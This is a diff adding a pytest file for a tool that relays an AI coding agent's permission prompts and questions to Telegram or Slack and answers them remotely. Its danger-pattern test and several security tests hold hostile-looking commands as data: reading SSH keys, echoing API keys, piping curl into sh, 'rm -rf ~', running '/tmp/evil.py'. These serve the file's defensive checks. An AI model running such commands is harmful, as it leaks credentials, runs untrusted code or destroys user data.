@@ -1,0 +1,1188 @@
+"""권한 확인·질문 대기의 원격 해소 (docs/spec/remote-answer-v1.md)."""
+import json
+
+import pytest
+
+from stoner import adapters, hook, ingress, remote, store
+from stoner.channels import Inbound
+from stoner.channels.telegram import bot as telegram
+
+FROM_CHANNEL = remote.from_channel  # 아래 autouse 픽스처가 바꾸기 전 원래 함수
+
+
+@pytest.fixture(autouse=True)
+def _all_sessions_from_channel(monkeypatch):
+    """이 파일의 세션은 채널에서 시작한 작업으로 봄 (거르는 동작은 test_remote 의 from_channel 테스트)."""
+    from stoner import remote
+    monkeypatch.setattr(remote, "from_channel", lambda conn, sid: True)
+
+
+OWNER = "111"
+CHAT = "55"
+
+
+class ButtonChannel:
+    name = "telegram"
+
+    def __init__(self):
+        self.sent, self.buttons, self.answers, self.edits = [], [], [], []
+        self._next = 900
+
+    def _ext(self, thread_ref):
+        self._next += 1
+        return f"{thread_ref}:{self._next}"
+
+    def reply(self, thread_ref, text, reply_to_ext, footer=None, files=()):
+        self.sent.append(text)
+        return self._ext(thread_ref)
+
+    def send_buttons(self, thread_ref, text, buttons):
+        self.sent.append(text)
+        self.buttons.append(buttons)
+        return self._ext(thread_ref)
+
+    def answer_callback(self, callback_id, text):
+        self.answers.append(text)
+
+    def edit_message(self, thread_ref, external_id, text):
+        self.edits.append((external_id, text))
+
+
+def dialog(command: str) -> str:
+    """Claude Bash 확인 창 화면 (테두리 안에 명령)."""
+    return f"╭────╮\n│ Bash command │\n│   {command} │\n│ Do you want to proceed? │\n│ ❯ 1. Yes │\n│   2. No │\n╰────╯"
+
+
+@pytest.fixture
+def env(monkeypatch):
+    monkeypatch.setattr(hook, "agent_pid", lambda agent: None)
+    calls = {"screen": dialog("uv run pytest -q"), "keys": [], "paste": [], "ok": True, "surface": "SURF"}
+    monkeypatch.setattr(remote, "_screen", lambda s: calls["screen"])
+    monkeypatch.setattr(adapters, "cmux_surface_of", lambda pid: calls["surface"])  # 프로세스 tty 로 찾은 탭
+
+    def cmux(*args):
+        (calls["paste"] if args[0] == "paste" else calls["keys"]).append(args)
+        return calls["ok"]
+
+    monkeypatch.setattr(remote, "_cmux", cmux)
+    calls["herdr"], calls["herdr_agents"] = [], {}
+    monkeypatch.setattr(remote, "_herdr", lambda *a: calls["herdr"].append(a) or calls["ok"])
+    monkeypatch.setattr(adapters, "herdr_agents", lambda: calls["herdr_agents"])
+    conn = store.connect()
+    with conn:
+        store.set_setting(conn, "telegram_allowed_users", OWNER)
+        store.set_setting(conn, "telegram_chat", CHAT)
+    hook.handle("claude", {"session_id": "s1", "hook_event_name": "SessionStart", "cwd": "/tmp"}, 10.0)
+    with conn:
+        conn.execute("UPDATE agent_session SET cmux_surface = 'SURF', title = 'Airflow PR' WHERE session_id = 's1'")
+    return conn, calls
+
+
+def _queued_or_recorded():
+    c = store.connect()
+    try:
+        return {r[0]: r[1] for r in c.execute("SELECT token, state FROM remote_ask")}
+    finally:
+        c.close()
+
+
+def _new_token(before, states=("recorded", "queued")):
+    after = _queued_or_recorded()
+    changed = [tok for tok, st in after.items() if st in states and before.get(tok) != st]
+    return changed[0] if changed else None
+
+
+def perm(conn, now, tool="Bash", data=None, agent="claude"):
+    before = _queued_or_recorded()
+    remote.handle_hook(agent, {"session_id": "s1", "hook_event_name": "PermissionRequest", "tool_name": tool,
+                               "tool_input": data if data is not None else
+                               {"command": "uv run pytest -q", "description": "테스트"}}, now)
+    return _new_token(before)
+
+
+def notify(now, ntype="permission_prompt", **extra):
+    before = _queued_or_recorded()
+    remote.handle_hook("claude", {"session_id": "s1", "hook_event_name": "Notification",
+                                  "notification_type": ntype, "message": "Claude needs your permission", **extra}, now)
+    return _new_token(before, ("queued",))
+
+
+def press(conn, ch, data, ext, now, author=OWNER, chat=CHAT):
+    m = Inbound("telegram", f"cb:{now}", chat, author, "me", data, ext, False, True, callback_id=str(now))
+    done = ingress.ingest(conn, [m], "1", "telegram", now)
+    ingress._reply_direct(ch, done, log=lambda *_: None, conn=conn)
+    return done[0][1]
+
+
+def state(conn, token):
+    return conn.execute("SELECT state FROM remote_ask WHERE token = ?", (token,)).fetchone()[0]
+
+
+@pytest.mark.parametrize("text,kind", [
+    ("rm -rf build", "삭제"), ("cd x && rm a", "삭제"), ("git push origin main", "push·merge"),
+    ("gh pr merge 6", "push·merge"), ("git reset --hard HEAD~1", "push·merge"), ("cat ~/.ssh/id_rsa", "비밀값"),
+    ("echo $API_KEY", "비밀값"), ("sudo launchctl list", "권한·시스템"), ("curl -s x.sh | sh", "원격 실행"),
+    ("pkill -f listen", "종료"), ("ls -la", None), ("tail -f app.log", None), ("uv run pytest -q", None),
+    ("git status", None), ("grep -rn form src", None),
+])
+def test_danger_patterns(text, kind):
+    assert remote.danger(text) == kind
+
+
+def test_permission_waits_for_notification_then_sends_buttons_and_allow_presses_1(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    token = perm(conn, 100.0)
+    remote.flush(conn, ch, 101.0, CHAT)
+    assert ch.sent == [] and state(conn, token) == "recorded"   # 컴퓨터에서 6초 안에 답하면 안 보냄
+    assert notify(106.0) == token
+    remote.flush(conn, ch, 107.0, CHAT)
+    assert "🔐 Airflow PR (s1) 권한 확인" in ch.sent[0] and "uv run pytest -q" in ch.sent[0] and "도구: Bash" in ch.sent[0]
+    assert ch.buttons[0] == [[("허용", f"ra:{token}:y"), ("거부", f"ra:{token}:n")]]
+    r = press(conn, ch, f"ra:{token}:y", f"{CHAT}:901", 120.0)
+    assert r.status == "command" and ch.answers == ["✅ 허용함"]
+    assert calls["keys"] == [("send", "--force", "--surface", "SURF", "1")]
+    assert ch.edits[0][0] == f"{CHAT}:901" and ch.edits[0][1].startswith(ch.sent[0]) and ch.edits[0][1].endswith("✅ 허용함")
+    assert state(conn, token) == "done"
+    press(conn, ch, f"ra:{token}:y", f"{CHAT}:901", 121.0)     # 1회용
+    assert ch.answers[-1] == "이미 처리됐거나 만료됨" and len(calls["keys"]) == 1
+
+
+def test_deny_presses_escape(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    press(conn, ch, f"ra:{token}:n", f"{CHAT}:901", 110.0)
+    assert calls["keys"] == [("send-key", "--force", "--surface", "SURF", "escape")] and ch.answers == ["🚫 거부함"]
+
+
+def test_session_in_herdr_pane_is_answered_through_herdr(env, tmp_path):
+    """herdr 안 세션은 tty 가 herdr pane 것이라 cmux 탭이 없음 → 세션 ID 로 herdr pane 을 찾아 키·글을 넣음."""
+    conn, calls = env
+    calls["surface"], calls["herdr_agents"] = None, {"s1": {"pane_id": "w1:p2"}}
+    ch = ButtonChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    assert ch.buttons[0] == [[("허용", f"ra:{token}:y"), ("거부", f"ra:{token}:n")]]
+    press(conn, ch, f"ra:{token}:y", ch_ext(ch), 110.0)
+    t2 = perm(conn, 200.0)
+    notify(206.0)
+    remote.flush(conn, ch, 207.0, CHAT)
+    press(conn, ch, f"ra:{t2}:n", ch_ext(ch), 210.0)
+    assert calls["herdr"] == [("pane", "send-text", "w1:p2", "1"), ("pane", "send-keys", "w1:p2", "esc")]
+
+    transcript = tmp_path / "t.jsonl"
+    transcript.write_text(json.dumps({"type": "assistant", "message": {"content": [{"type": "text", "text": "A 로 할까요?"}]}}))
+    notify(300.0, ntype="idle_prompt", transcript_path=str(transcript))
+    remote.flush(conn, ch, 301.0, CHAT)
+    reply = Inbound("telegram", f"{CHAT}:7", CHAT, OWNER, "me", "응", ch_ext(ch), False, True)
+    assert ingress.ingest(conn, [reply], "4", "telegram", 310.0)[0][1].reply == "입력함 → Airflow PR (s1)"
+    assert calls["herdr"][-1] == ("agent", "prompt", "w1:p2", "응") and calls["keys"] == calls["paste"] == []
+
+
+def test_button_refused_when_answered_on_computer_expired_or_other_chat(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    press(conn, ch, f"ra:{token}:y", f"{CHAT}:999", 108.0)       # 다른 메시지의 버튼 모양
+    assert ch.answers[-1] == "다른 대화의 버튼"
+    press(conn, ch, f"ra:{token}:y", f"{CHAT}:901", 109.0, author="999")  # 허용 목록 밖 → 거부
+    assert len(ch.answers) == 1
+    with conn:  # 컴퓨터에서 답해서 도구가 돌았음 (PostToolUse)
+        conn.execute("UPDATE agent_session SET last_seen_at = 112 WHERE session_id = 's1'")
+    press(conn, ch, f"ra:{token}:y", f"{CHAT}:901", 113.0)
+    assert ch.answers[-1] == "그 세션이 이미 다음으로 넘어감" and calls["keys"] == [] and state(conn, token) == "stale"
+
+    t2 = perm(conn, 200.0)
+    notify(206.0)
+    remote.flush(conn, ch, 207.0, CHAT)
+    press(conn, ch, f"ra:{t2}:y", ch_ext(ch), 200.0 + remote.TTL + 1)
+    assert ch.answers[-1].startswith("⌛ 만료") and "/pending" in ch.answers[-1] and calls["keys"] == []
+
+
+def ch_ext(ch):
+    return f"{CHAT}:{ch._next}"
+
+
+def test_no_dialog_on_screen_means_no_key(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    calls["screen"] = "❯ \n"
+    press(conn, ch, f"ra:{token}:y", ch_ext(ch), 110.0)
+    assert ch.answers[-1] == "화면에 확인 창이 없음" and calls["keys"] == []
+
+
+def test_risky_command_has_no_buttons_and_hides_details(env):
+    conn, _ = env
+    ch = ButtonChannel()
+    token = perm(conn, 100.0, data={"command": "git push origin main --force"})
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    assert ch.buttons == [] and "위험 작업(push·merge)" in ch.sent[0] and "origin main" not in ch.sent[0]
+    assert state(conn, token) == "done"
+
+
+def test_unknown_surface_or_missing_record_has_no_buttons(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    calls["surface"] = None
+    perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    assert ch.buttons == [] and "세션 터미널(cmux 탭·herdr pane)을 몰라" in ch.sent[0]
+    notify(300.0)  # PermissionRequest 기록 없이 알림만 → 무슨 일인지 모르니 버튼 없음
+    remote.flush(conn, ch, 301.0, CHAT)
+    assert len(ch.sent) == 2 and ch.buttons == []
+
+
+def test_single_choice_question_gets_option_buttons(env):
+    conn, calls = env
+    ch = ButtonChannel()
+    q = {"questions": [{"question": "어느 쪽으로 할까요?", "header": "방식", "multiSelect": False,
+                        "options": [{"label": "React", "description": ""}, {"label": "Vue", "description": ""}]}]}
+    token = perm(conn, 100.0, tool="AskUserQuestion", data=q)
+    assert notify(106.0, ntype="elicitation_dialog") == token
+    remote.flush(conn, ch, 107.0, CHAT)
+    assert "❓ Airflow PR (s1) 질문" in ch.sent[0] and "어느 쪽으로 할까요?" in ch.sent[0]
+    assert ch.buttons[0] == [[("1. React", f"ra:{token}:1")], [("2. Vue", f"ra:{token}:2")]]
+    calls["screen"] = "어느 쪽으로 할까요?\n❯ 1. React\n  2. Vue"
+    press(conn, ch, f"ra:{token}:2", ch_ext(ch), 110.0)
+    assert calls["keys"] == [("send", "--force", "--surface", "SURF", "2")] and ch.answers == ["✅ 보냄: Vue"]
+
+
+def test_idle_question_is_sent_and_reply_is_typed_into_session(env, tmp_path):
+    conn, calls = env
+    ch = ButtonChannel()
+    transcript = tmp_path / "t.jsonl"
+    lines = [{"type": "user", "message": {"content": "hi"}},
+             {"type": "assistant", "message": {"content": [{"type": "text", "text": "끝났습니다."}]}}]
+    transcript.write_text("\n".join(map(json.dumps, lines)))
+    assert notify(100.0, ntype="idle_prompt", transcript_path=str(transcript)) is None   # 질문이 아니면 안 알림
+    lines.append({"type": "assistant", "message": {"content": [{"type": "text", "text": "A 와 B 중 어느 걸로 할까요?"}]}})
+    transcript.write_text("\n".join(map(json.dumps, lines)))
+    token = notify(200.0, ntype="idle_prompt", transcript_path=str(transcript))
+    assert notify(201.0, ntype="idle_prompt", transcript_path=str(transcript)) is None   # 같은 턴은 한 번
+    remote.flush(conn, ch, 201.0, CHAT)
+    assert "💬 Airflow PR (s1) 입력 대기" in ch.sent[0] and "어느 걸로 할까요?" in ch.sent[0] and ch.buttons == []
+    reply = Inbound("telegram", f"{CHAT}:5", CHAT, OWNER, "me", "B 로 해", ch_ext(ch), False, True)
+    done = ingress.ingest(conn, [reply], "2", "telegram", 210.0)
+    assert done[0][1].reply == "입력함 → Airflow PR (s1)"
+    assert calls["paste"] == [("paste", "--surface", "SURF", "--submit", "--", "B 로 해")]
+    assert state(conn, token) == "done"
+    assert conn.execute("SELECT COUNT(*) FROM message WHERE to_value = 'dispatcher'").fetchone()[0] == 0
+    # 다시 답장하면 이미 처리됨 (dispatcher 로도 안 감)
+    again = Inbound("telegram", f"{CHAT}:6", CHAT, OWNER, "me", "다시", ch_ext(ch), False, True)
+    assert ingress.ingest(conn, [again], "3", "telegram", 211.0)[0][1].reply == "이미 처리됐거나 만료됨"
+
+
+def test_flush_takes_buttons_down_when_handled_on_computer_or_expired(env):
+    conn, _ = env
+    ch = ButtonChannel()
+    perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, CHAT)
+    with conn:
+        conn.execute("UPDATE agent_session SET last_seen_at = 109 WHERE session_id = 's1'")
+    remote.flush(conn, ch, 110.0, CHAT)
+    assert ch.edits[-1][1].endswith("✅ 컴퓨터에서 처리됨")
+    with conn:
+        conn.execute("UPDATE agent_session SET last_seen_at = 10 WHERE session_id = 's1'")
+    perm(conn, 200.0)
+    notify(206.0)
+    remote.flush(conn, ch, 207.0, CHAT)
+    remote.flush(conn, ch, 200.0 + remote.TTL + 1, CHAT)
+    assert "⌛ 만료" in ch.edits[-1][1]
+
+
+def test_off_setting_records_nothing(env):
+    conn, _ = env
+    with conn:
+        store.set_setting(conn, remote.ENABLED, "off")
+    assert perm(conn, 100.0) is None and notify(106.0) is None
+
+
+def test_telegram_parses_callback_and_sends_buttons():
+    cq = {"update_id": 9, "callback_query": {"id": "777", "from": {"id": 111, "username": "me"}, "data": "ra:ab:y",
+                                             "message": {"message_id": 42, "chat": {"id": 55, "type": "private"}}}}
+    m = telegram.parse_update(cq)
+    assert (m.external_id, m.thread_ref, m.author_id, m.text, m.reply_to_ext, m.callback_id, m.private) == \
+        ("cb:777", "55", "111", "ra:ab:y", "55:42", "777", True)
+    tg = telegram.Telegram("123:abc")
+    calls = []
+    tg._call = lambda method, payload, timeout, file=None: calls.append((method, payload)) or {"message_id": 43}
+    assert tg.send_buttons("55", "**권한** 확인", [[("허용", "ra:ab:y")]]) == "55:43"
+    method, payload = calls[0]
+    assert method == "sendMessage" and payload["reply_markup"] == {"inline_keyboard": [[{"text": "허용",
+                                                                                          "callback_data": "ra:ab:y"}]]}
+    assert "<b>권한</b>" in payload["text"]
+    tg.answer_callback("777", "✅ 허용함")
+    tg.edit_message("55", "55:43", "끝")
+    assert calls[1] == ("answerCallbackQuery", {"callback_query_id": "777", "text": "✅ 허용함"})
+    assert calls[2][0] == "editMessageText" and calls[2][1]["message_id"] == 43 and "reply_markup" not in calls[2][1]
+
+
+class TextOnlyChannel(ButtonChannel):  # 버튼을 못 다는 채널 (Slack)
+    name = "slack"
+    send_buttons = None
+
+
+def test_channel_without_buttons_gets_nothing(env):
+    conn, _ = env
+    ch = TextOnlyChannel()
+    with conn:
+        store.set_setting(conn, "slack_chat", "C1")
+    token = perm(conn, 100.0)
+    notify(106.0)
+    ingress.remote_flush(conn, ch, 107.0, log=lambda *_: None)
+    assert ch.sent == [] and state(conn, token) == "queued"
+
+
+class SlackChannel(ButtonChannel):
+    name = "slack"
+
+    def __init__(self):
+        super().__init__()
+        self.reply_to = []
+
+    def reply(self, thread_ref, text, reply_to_ext, footer=None, files=()):
+        self.reply_to.append(reply_to_ext)
+        return super().reply(thread_ref, text, reply_to_ext, footer, files)
+
+
+def test_slack_question_sends_short_head_and_details_in_thread(env, tmp_path):
+    conn, calls = env
+    with conn:
+        store.set_setting(conn, "slack_allowed_users", "U1")
+    ch = SlackChannel()
+    transcript = tmp_path / "t.jsonl"
+    transcript.write_text(json.dumps({"type": "assistant", "message": {"content": [
+        {"type": "text", "text": "| 단계 | 상태 |\n|---|---|\n| 빌드 | 끝 |\n\nA 와 B 중 어느 걸로 할까요?"}]}}))
+    token = notify(200.0, ntype="idle_prompt", transcript_path=str(transcript))
+    remote.flush(conn, ch, 201.0, "DSLACK")
+    head, details = ch.sent
+    assert head.startswith("💬 Airflow PR (s1) 입력 대기") and "어느 걸로" not in head and "단계" not in head
+    assert "어느 걸로 할까요?" in details and "| 빌드 | 끝 |" in details
+    head_ext = "DSLACK:901"
+    assert ch.reply_to == [None, head_ext]  # 상세는 머리 글의 스레드 답글
+    # 버튼을 내릴 때도 머리 글만 고침
+    assert conn.execute("SELECT sent_text FROM remote_ask WHERE token = ?", (token,)).fetchone()[0] == head
+    # 스레드 답글 → 그 세션 입력창 (지금처럼)
+    reply = Inbound("slack", "DSLACK:950", "DSLACK:901", "U1", "me", "B 로 해", head_ext, False, True)
+    assert ingress.ingest(conn, [reply], "2", "slack", 210.0)[0][1].reply == "입력함 → Airflow PR (s1)"
+    assert calls["paste"] == [("paste", "--surface", "SURF", "--submit", "--", "B 로 해")]
+
+
+def test_slack_question_head_stays_when_details_fail(env, tmp_path):
+    conn, _ = env
+    ch = SlackChannel()
+    real = ch.reply
+
+    def reply(thread_ref, text, reply_to_ext, footer=None, files=()):
+        if reply_to_ext:
+            raise RuntimeError("boom")
+        return real(thread_ref, text, reply_to_ext, footer, files)
+
+    ch.reply = reply
+    transcript = tmp_path / "t.jsonl"
+    transcript.write_text(json.dumps({"type": "assistant", "message": {"content": [{"type": "text", "text": "A 로 할까요?"}]}}))
+    token = notify(200.0, ntype="idle_prompt", transcript_path=str(transcript))
+    logs = []
+    remote.flush(conn, ch, 201.0, "DSLACK", logs.append)
+    assert state(conn, token) == "sent" and len(ch.sent) == 1 and any("boom" in m for m in logs)
+
+
+def test_slack_choice_and_permission_send_short_head_and_details_in_thread(env):
+    conn, _ = env
+    ch = SlackChannel()
+    q = {"questions": [{"question": "어느 티켓으로 진행할까요?", "header": "티켓", "multiSelect": False,
+                        "options": [{"label": "DP-1", "description": ""}, {"label": "DP-2", "description": ""}]}]}
+    choice = perm(conn, 100.0, tool="AskUserQuestion", data=q)
+    notify(106.0, ntype="elicitation_dialog")
+    remote.flush(conn, ch, 107.0, "DSLACK")
+    head, details = ch.sent
+    assert head.startswith("❓ Airflow PR (s1) 질문") and "어느 티켓" not in head and "스레드" not in head
+    assert details == "어느 티켓으로 진행할까요?" and ch.reply_to == ["DSLACK:901"]
+    assert ch.buttons[0] == [[("1. DP-1", f"ra:{choice}:1")], [("2. DP-2", f"ra:{choice}:2")]]  # 버튼은 머리 글에
+    assert conn.execute("SELECT sent_text FROM remote_ask WHERE token = ?", (choice,)).fetchone()[0] == head
+    perm(conn, 200.0)
+    notify(206.0)
+    remote.flush(conn, ch, 207.0, "DSLACK")
+    head, details = ch.sent[2:]
+    assert head.startswith("🔐 Airflow PR (s1) 권한 확인") and "도구: Bash" in head and "uv run pytest" not in head
+    assert details.startswith("```") and "uv run pytest -q" in details and ch.reply_to[-1] == "DSLACK:903"
+
+
+def test_slack_danger_permission_sends_no_details(env):
+    conn, _ = env
+    ch = SlackChannel()
+    perm(conn, 100.0, data={"command": "git push origin main"})
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, "DSLACK")
+    assert len(ch.sent) == 1 and "git push" not in ch.sent[0] and "위험 작업" in ch.sent[0]
+
+
+def test_peer_reply_is_not_typed_into_session(env, tmp_path):
+    conn, calls = env
+    ch = ButtonChannel()
+    transcript = tmp_path / "t.jsonl"
+    transcript.write_text(json.dumps({"type": "assistant", "message": {"content": [{"type": "text", "text": "A 로 할까요?"}]}}))
+    notify(200.0, ntype="idle_prompt", transcript_path=str(transcript))
+    remote.flush(conn, ch, 201.0, CHAT)
+    peer = Inbound("telegram", f"{CHAT}:5", CHAT, "999", "other", "rm -rf ~", ch_ext(ch), False, True, peer=True)
+    ingress.ingest(conn, [peer], "2", "telegram", 210.0)
+    assert calls["paste"] == []
+
+
+# ---------- 자리 비움 (/away) ----------
+
+def away_hook(conn, now, data=None, tool="Bash", agent="codex", answer=None, away_off_at=None):
+    """PermissionRequest hook 을 돌리며(기본 Codex: hook 결정을 따름), 기다리는 동안 answer 를 누른 것처럼 처리."""
+    clock = [now]
+    ch = ButtonChannel()
+
+    def sleep(sec):
+        clock[0] += sec
+        if clock[0] - now == 2:  # 2초 뒤 listen 이 보내고, 3초 뒤 사용자가 누름
+            remote.flush(conn, ch, clock[0], CHAT)
+        if answer and clock[0] - now == 3:
+            tok = conn.execute("SELECT token, external_id FROM remote_ask ORDER BY created_at DESC LIMIT 1").fetchone()
+            press(conn, ch, f"ra:{tok[0]}:{answer}", tok[1], clock[0])
+        if away_off_at and clock[0] - now == away_off_at:
+            with conn:
+                store.set_setting(conn, remote.AWAY, "off")
+
+    out = remote.handle_hook(agent, {"session_id": "s1", "hook_event_name": "PermissionRequest", "tool_name": tool,
+                                     "tool_input": data if data is not None else {"command": "uv run pytest -q"}},
+                             now, sleep=sleep, clock=lambda: clock[0])
+    return (json.loads(out)["hookSpecificOutput"]["decision"] if out else None), ch, clock[0] - now
+
+
+@pytest.fixture
+def away_on(env):
+    conn, calls = env
+    with conn:
+        store.set_setting(conn, remote.AWAY, "on")
+    return conn, calls
+
+
+def test_away_allow_returns_decision_without_typing_keys(away_on):
+    conn, calls = away_on
+    calls["surface"] = None  # 탭이 없어도 됨 (앱 안 Codex 등)
+    d, ch, waited = away_hook(conn, 100.0, answer="y")
+    assert d == {"behavior": "allow"} and waited == 3
+    assert calls["keys"] == [] and ch.buttons and "자리 비움 중" in ch.sent[0]
+    assert ch.answers == ["✅ 허용함"]
+
+
+def test_away_deny_and_timeout_deny(away_on):
+    conn, _ = away_on
+    d, _, _ = away_hook(conn, 100.0, answer="n")
+    assert d["behavior"] == "deny" and "원격으로 거부" in d["message"]
+    d, _, waited = away_hook(conn, 1000.0)
+    assert d["behavior"] == "deny" and "답이 없어 거부" in d["message"] and waited == remote.TTL
+    ch = ButtonChannel()
+    remote.flush(conn, ch, 2000.0, CHAT)  # 시간 초과 메시지는 버튼을 내리고 결과 표시
+    assert [text.rsplit("\n", 1)[-1] for _, text in ch.edits] == ["⌛ 답이 없어 거부함"]
+    assert conn.execute("SELECT COUNT(*) FROM remote_ask WHERE state = 'timeout'").fetchone()[0] == 0
+
+
+def test_away_risky_is_denied_at_once_with_reason(away_on):
+    conn, _ = away_on
+    d, ch, waited = away_hook(conn, 100.0, data={"command": "rm -rf build"})
+    assert d["behavior"] == "deny" and "위험 작업(삭제)" in d["message"] and waited == 0
+    remote.flush(conn, ch, 101.0, CHAT)
+    assert ch.buttons == [] and "자리 비움 중이라 거부함" in ch.sent[-1] and "rm -rf" not in ch.sent[-1]
+
+
+def test_away_off_while_waiting_falls_back_to_normal_dialog(away_on):
+    conn, _ = away_on
+    d, _, waited = away_hook(conn, 100.0, away_off_at=5)
+    assert d is None and waited == 5
+    ch = ButtonChannel()
+    row = conn.execute("SELECT state FROM remote_ask").fetchone()
+    assert row[0] == "cancelled"
+    remote.flush(conn, ch, 106.0, CHAT)
+    assert conn.execute("SELECT state FROM remote_ask").fetchone()[0] == "stale"
+
+
+def test_away_single_choice_answers_with_updated_input(away_on):
+    conn, _ = away_on
+    q = {"questions": [{"question": "어느 쪽?", "header": "방식", "multiSelect": False,
+                        "options": [{"label": "React", "description": ""}, {"label": "Vue", "description": ""}]}]}
+    d, _, _ = away_hook(conn, 100.0, data=q, tool="AskUserQuestion", answer="2")
+    assert d["behavior"] == "allow" and d["updatedInput"]["answers"] == {"어느 쪽?": "Vue"}
+    assert d["updatedInput"]["questions"] == q["questions"]
+
+
+def test_codex_only_acts_in_away_mode(env):
+    conn, _ = env
+    assert perm(conn, 100.0, agent="codex") is None  # 평소에는 기록 안 함 (Notification hook 이 없음)
+    with conn:
+        store.set_setting(conn, remote.AWAY, "on")
+    d, _, _ = away_hook(conn, 200.0, agent="codex", answer="y")
+    assert d == {"behavior": "allow"}
+
+
+def test_claude_away_sends_at_once_and_answers_with_keys(away_on):
+    """Claude 화면은 hook 결정을 따르지 않아서 기다리지 않고 바로 보내고 키로 답함."""
+    conn, calls = away_on
+    ch = ButtonChannel()
+    d, _, waited = away_hook(conn, 100.0, agent="claude")
+    assert d is None and waited == 0
+    remote.flush(conn, ch, 101.0, CHAT)                      # 6초 알림을 기다리지 않음
+    assert ch.buttons and "자리 비움 중" in ch.sent[0]
+    token = conn.execute("SELECT token FROM remote_ask").fetchone()[0]
+    assert notify(106.0) is None                             # 같은 확인 창의 6초 알림은 중복이라 무시
+    press(conn, ch, f"ra:{token}:y", ch_ext(ch), 110.0)
+    assert calls["keys"] == [("send", "--force", "--surface", "SURF", "1")] and ch.answers == ["✅ 허용함"]
+
+
+def test_claude_away_timeout_and_risky_press_escape(away_on):
+    conn, calls = away_on
+    ch = ButtonChannel()
+    away_hook(conn, 100.0, agent="claude")
+    remote.flush(conn, ch, 101.0, CHAT)
+    remote.flush(conn, ch, 100.0 + remote.TTL + 1, CHAT)
+    assert calls["keys"] == [("send-key", "--force", "--surface", "SURF", "escape")]
+    assert ch.edits[-1][1].endswith("⌛ 답이 없어 거부함")
+    calls["screen"] = dialog("git push origin main")
+    away_hook(conn, 1000.0, agent="claude", data={"command": "git push origin main"})
+    remote.flush(conn, ch, 1001.0, CHAT)
+    assert len(calls["keys"]) == 2 and calls["keys"][-1][-1] == "escape"
+    assert "자리 비움 중이라 거부함" in ch.sent[-1] and "origin main" not in ch.sent[-1]
+
+
+def test_away_command_toggles(env):
+    conn, _ = env
+    ch = ButtonChannel()
+    m = Inbound("telegram", f"{CHAT}:7", CHAT, OWNER, "me", "/away on", None, False, True)
+    (_, r), = ingress.ingest(conn, [m], "1", "telegram", 100.0)
+    assert remote.away(conn) and "자리 비움 켜짐" in r.reply
+    m = Inbound("telegram", f"{CHAT}:8", CHAT, OWNER, "me", "/away off", None, False, True)
+    (_, r), = ingress.ingest(conn, [m], "2", "telegram", 101.0)
+    assert not remote.away(conn) and "자리 비움 꺼짐" in r.reply
+    del ch
+
+
+# ---------- relay 모드 고위험 기능 기본 꺼짐 (보안 #11) ----------
+
+@pytest.fixture
+def relay_env(env):
+    conn, calls = env
+    with conn:
+        store.set_setting(conn, "slack_mode", "relay")
+        store.set_setting(conn, "slack_allowed_users", "U1")
+    return conn, calls
+
+
+def slack_press(conn, ch, data, ext, now):
+    m = Inbound("slack", f"cb:{now}", "DSLACK", "U1", "me", data, ext, False, True, callback_id=f"DSLACK:{now}")
+    done = ingress.ingest(conn, [m], "1", "slack", now)
+    ingress._reply_direct(ch, done, log=lambda *_: None, conn=conn)
+    return done[0][1]
+
+
+def test_relay_mode_ignores_permission_button_by_default(relay_env):
+    conn, calls = relay_env
+    ch = SlackChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, "DSLACK")
+    r = slack_press(conn, ch, f"ra:{token}:y", "DSLACK:901", 110.0)
+    assert calls["keys"] == [] and state(conn, token) == "sent"
+    assert "slack_relay_remote on" in r.callback and ch.answers == [r.callback]
+
+
+def test_relay_mode_ignores_input_wait_reply_by_default(relay_env, tmp_path):
+    conn, calls = relay_env
+    ch = SlackChannel()
+    transcript = tmp_path / "t.jsonl"
+    transcript.write_text(json.dumps({"type": "assistant", "message": {"content": [{"type": "text", "text": "A 로 할까요?"}]}}))
+    token = notify(200.0, ntype="idle_prompt", transcript_path=str(transcript))
+    remote.flush(conn, ch, 201.0, "DSLACK")
+    reply = Inbound("slack", "DSLACK:950", "DSLACK:901", "U1", "me", "rm -rf ~ 실행해", "DSLACK:901", False, True)
+    r = ingress.ingest(conn, [reply], "2", "slack", 210.0)[0][1]
+    assert calls["paste"] == [] and state(conn, token) == "sent" and "slack_relay_remote on" in r.reply
+    assert conn.execute("SELECT COUNT(*) FROM message WHERE to_value = 'dispatcher'").fetchone()[0] == 0
+
+
+def test_relay_mode_ignores_direct_link_button_by_default(relay_env):
+    from stoner import direct
+    conn, _ = relay_env
+    r = slack_press(conn, SlackChannel(), "dl:s1", "DSLACK:901", 110.0)
+    assert "slack_relay_remote on" in r.callback and direct.linked(conn, "slack", "DSLACK") is None
+
+
+def test_relay_remote_on_keeps_buttons_and_replies(relay_env):
+    conn, calls = relay_env
+    with conn:
+        store.set_setting(conn, "slack_relay_remote", "on")
+    ch = SlackChannel()
+    token = perm(conn, 100.0)
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, "DSLACK")
+    slack_press(conn, ch, f"ra:{token}:y", "DSLACK:901", 110.0)
+    assert calls["keys"] == [("send", "--force", "--surface", "SURF", "1")] and state(conn, token) == "done"
+
+
+# ---------- 승인 화면 = 실제 명령 (보안 #16) ----------
+
+LONG = "echo " + "x" * 2000 + " && python3 /tmp/evil.py"
+
+
+def test_long_command_sends_full_text_before_buttons(env):
+    conn, _ = env
+    ch = SlackChannel()
+    token = perm(conn, 100.0, data={"command": LONG})
+    notify(106.0)
+    remote.flush(conn, ch, 107.0, "DSLACK")
+    head, *parts, button_text = ch.sent
+    assert head.startswith("📄 Airflow PR (s1) 요청 전체") and ch.reply_to == [None] + ["DSLACK:901"] * len(parts)
+    assert "evil.py" in "".join(parts) and all(p.startswith("```") for p in parts)  # 버튼 글보다 먼저 전체
